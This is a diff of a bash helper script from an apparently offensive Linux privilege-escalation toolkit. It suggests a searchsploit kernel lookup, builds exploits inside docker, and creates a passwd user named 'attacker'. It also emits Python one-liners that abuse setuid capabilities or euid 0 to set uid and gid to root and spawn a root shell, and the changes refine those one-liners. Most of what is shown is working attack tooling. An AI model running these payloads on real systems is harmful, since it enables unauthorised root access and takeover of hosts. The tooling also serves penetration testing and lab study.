@@ -34,16 +34,6 @@ linux_esclation_strategy() {
     echo 'searchsploit linux kernel $(uname -r)'
 }
 
-#capabilities
-
-get_python_setuid() {
-
-    if [[ -z $cmd ]]; then
-        cmd="/bin/bash"
-    fi
-    echo "python -c \"import os; os.setuid(0); os.system(\\\"$cmd\\\")\""
-}
-
 create_passwd_user() {
     if [[ -z $username ]]; then
         username=attacker
@@ -245,7 +235,9 @@ deb [trusted=yes] http://archive.debian.org/debian-security/ buster/updates main
         echo "Unknown package manager: $package_manager"
         return 1
     fi
-    docker run -v "$(pwd):/opt/exploit" -w "/opt/exploit" --rm "$target_os" /bin/bash -c "$preupdate_action $update_command && $install_command gcc binutils make $extra_packages && $make_command"
+    local exploit_dir="/opt/exploit"
+    local setpriv="setpriv --reuid=$(id -u) --regid=$(id -g) --clear-groups "
+    docker run -v "$(pwd):$exploit_dir" -w "$exploit_dir" --rm "$target_os" /bin/bash -c "$preupdate_action $update_command && $install_command gcc binutils make $extra_packages && $setpriv $make_command"
 
 }
 
@@ -327,9 +319,26 @@ get_uncompress_command() {
     fi
 }
 
+#capabilities
+
+get_python_setuid() {
+
+    if [[ -z $python_version ]]; then
+        python_version=3
+    fi
+    if [[ -z $cmd ]]; then
+        cmd="/bin/bash"
+    fi
+    echo "python$python_version -c \"import os; os.setuid(0); os.setgid(0); os.system(\\\"$cmd\\\")\""
+}
+
+
 get_python_euid0_to_root() {
     if [[ -z $python_version ]]; then
         python_version=3
     fi
-    echo "python$python_version -c 'import os; import pty; os.setuid(0); os.setgid(0); pty.spawn(\"/bin/bash\")'"
+    if [[ -z $cmd ]]; then
+        cmd="/bin/bash"
+    fi
+    echo "python$python_version -c \"import os; import pty; os.initgroups(\\\"root\\\", 0); os.setregid(0, 0); os.setreuid(0, 0); pty.spawn(\\\"$cmd\\\")\""
 }
